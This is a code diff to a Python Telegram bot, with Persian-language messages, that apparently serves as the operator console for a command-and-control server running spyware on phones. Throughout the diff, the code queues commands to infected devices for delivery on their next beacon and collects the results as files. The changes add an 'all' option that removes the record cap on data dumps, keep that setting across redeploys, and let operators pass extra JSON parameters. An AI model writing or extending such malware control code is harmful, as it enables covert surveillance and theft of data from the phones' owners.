@@ -125,6 +125,14 @@ COMMANDS: dict[str, str] = {
     "discovery": "🔎 همه‌چیز",
 }
 
+# How many records a dump may return. "all" removes the cap entirely.
+LIMITS: dict[str, str] = {
+    "50": "۵۰",
+    "200": "۲۰۰",
+    "500": "۵۰۰",
+    "all": "کل",
+}
+
 STATUS = {
     "pending": "در صف",
     "sent": "ارسال‌شده",
@@ -186,10 +194,13 @@ class C2Client:
     async def device(self, key: str) -> dict[str, Any]:
         return await self._json("GET", f"/api/devices/{quote(key, safe='')}")
 
-    async def send_command(self, key: str, command: str) -> dict[str, Any]:
-        return await self._json(
-            "POST", "/api/command", json={"device_key": key, "command": command}
-        )
+    async def send_command(
+        self, key: str, command: str, params: str | None = None
+    ) -> dict[str, Any]:
+        body: dict[str, Any] = {"device_key": key, "command": command}
+        if params is not None:
+            body["params"] = params
+        return await self._json("POST", "/api/command", json=body)
 
     async def artifacts(self, limit: int = 12) -> list[dict[str, Any]]:
         data = await self._json("GET", "/api/artifacts", params={"limit": limit})
@@ -381,6 +392,39 @@ def files_view(
     return text, InlineKeyboardMarkup(inline_keyboard=rows)
 
 
+# Selected record cap per device, e.g. {"abc123": "all"}. Defaults to "all" so
+# a dump is never silently truncated (the old build capped at 1000/950/200).
+DEVICE_LIMITS: dict[str, str] = {}
+
+
+def limit_for(key: str) -> str:
+    return DEVICE_LIMITS.get(key, "all")
+
+
+def load_device_limits() -> None:
+    """Restore per-device caps so a redeploy does not reset them to a default."""
+    raw = store.get_setting("device_limits")
+    if not raw:
+        return
+    try:
+        saved = json.loads(raw)
+    except (TypeError, ValueError):
+        return
+    if isinstance(saved, dict):
+        DEVICE_LIMITS.update(
+            {str(k): str(v) for k, v in saved.items() if str(v) in LIMITS}
+        )
+
+
+def save_device_limits() -> None:
+    store.set_setting("device_limits", json.dumps(DEVICE_LIMITS))
+
+
+def limit_params(key: str) -> str:
+    value = limit_for(key)
+    return json.dumps({"count": "all" if value == "all" else value})
+
+
 def command_keyboard(key: str) -> InlineKeyboardMarkup:
     items = list(COMMANDS.items())
     rows: list[list[InlineKeyboardButton]] = []
@@ -393,6 +437,15 @@ def command_keyboard(key: str) -> InlineKeyboardMarkup:
                 for name, label in items[index : index + 2]
             ]
         )
+    current = limit_for(key)
+    limit_row = [
+        InlineKeyboardButton(
+            text=("• " if value == current else "") + label,
+            callback_data=f"lim:{key}:{value}",
+        )
+        for value, label in LIMITS.items()
+    ]
+    rows.append(limit_row)
     rows.append([InlineKeyboardButton(text="⬅️ بازگشت", callback_data="devs")])
     return InlineKeyboardMarkup(inline_keyboard=rows)
 
@@ -661,13 +714,30 @@ async def on_command(callback: CallbackQuery, c2: C2Client) -> None:
     if command not in COMMANDS:
         await callback.answer("دستور ناشناس", show_alert=True)
         return
-    result = await c2.send_command(key, command)
+    result = await c2.send_command(key, command, limit_params(key))
     await callback.answer("ثبت شد ✅")
     if callback.message is not None:
         await callback.message.answer(
             f"✅ <b>{esc(command)}</b> برای <code>{esc(key)}</code>"
             f" در صف گذاشته شد (id {result.get('id')}).\n"
+            f"تعداد: {esc(LIMITS.get(limit_for(key), 'کل'))}\n"
             "با بیکن بعدی به گوشی می‌رسد؛ نتیجه در /files ظاهر می‌شود."
+        )
+
+@dp.callback_query(F.data.startswith("lim:"))
+async def on_limit(callback: CallbackQuery, c2: C2Client) -> None:
+    _, key, value = (callback.data or "").split(":", 2)
+    if value not in LIMITS:
+        await callback.answer("مقدار ناشناس", show_alert=True)
+        return
+    DEVICE_LIMITS[key] = value
+    save_device_limits()
+    await callback.answer(f"تعداد: {LIMITS[value]}")
+    if callback.message is not None:
+        await safe_edit(
+            callback.message,
+            device_card(await c2.device(key)),
+            command_keyboard(key),
         )
 
 
@@ -677,20 +747,25 @@ async def on_cmd_direct(
 ) -> None:
     parts = (command.args or "").split()
     allowed = "، ".join(f"<code>{name}</code>" for name in COMMANDS)
-    if len(parts) != 2:
+    if len(parts) < 2:
         await message.answer(
-            "استفاده: <code>/cmd &lt;device_key&gt; &lt;command&gt;</code>\n\n"
-            f"دستورهای مجاز: {allowed}"
+            "استفاده: <code>/cmd &lt;device_key&gt; &lt;command&gt; [params]</code>\n\n"
+            f"دستورهای مجاز: {allowed}\n"
+            "مثال پارامتر: <code>{\"count\":\"500\"}</code> یا <code>{\"count\":\"all\"}</code>"
         )
         return
-    key, name = parts
+    key, name = parts[0], parts[1]
+    # Re-join everything after the command so a hand-typed JSON object survives
+    # spaces: {"count": "all"} would otherwise split into three tokens.
+    params = " ".join(parts[2:]) if len(parts) > 2 else None
     if name not in COMMANDS:
         await message.answer(f"دستور ناشناس. مجازها: {allowed}")
         return
-    result = await c2.send_command(key, name)
+    result = await c2.send_command(key, name, params)
     await message.answer(
         f"✅ <b>{esc(name)}</b> برای <code>{esc(key)}</code>"
-        f" در صف گذاشته شد (id {result.get('id')})."
+        + (f" با پارامتر <code>{esc(params)}</code>" if params else "")
+        + f" در صف گذاشته شد (id {result.get('id')})."
     )
 
 
@@ -781,6 +856,7 @@ async def serve(
 
     store.init_db()
     ALLOWED_IDS.update(_load_saved_ids())
+    load_device_limits()
 
     if not ALLOWED_IDS:
         raise BotConfigError(
